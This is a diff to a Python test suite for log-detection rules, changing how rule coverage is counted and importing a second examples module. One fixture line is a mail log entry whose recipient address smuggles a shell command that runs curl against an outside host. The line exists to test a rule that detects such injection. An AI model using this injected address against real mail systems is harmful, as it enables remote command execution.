@@ -427,6 +427,8 @@ RULES.update({    # 2026-12-28, second part
     "Command in the Address of a Mail": ([log("postfix/smtpd[7]", f'NOQUEUE: reject: RCPT from x[{BAD}]: 550 5.1.1; from=<a@b.example> to=<"aabb$(curl${{IFS}}203.0.113.9)"@mail.example> proto=ESMTP')], [log("postfix/smtp[7]", "4A1: to=<bob@mail.example>, relay=10.0.0.8[10.0.0.8]:25, status=sent (250 2.0.0 Ok)")]),
 })
 
+import test_rule_examples as more  # noqa: E402
+
 
 class Rules(unittest.TestCase):
     @classmethod
@@ -450,7 +452,8 @@ class Rules(unittest.TestCase):
 
     def test_every_rule_has_examples(self):
         self.assertEqual(self.loaded["skipped"], {})
-        self.assertEqual(set(self.levels), set(RULES))
+        elsewhere = {e["title"] for e in more.EXAMPLES if e["file"].startswith("sigma-linux/")}     # tests/test_rule_examples.py runs these
+        self.assertEqual(set(self.levels) - elsewhere, set(RULES))
 
     def test_each_rule_fires_on_its_act_only(self):
         for title, (hits, quiet) in RULES.items():
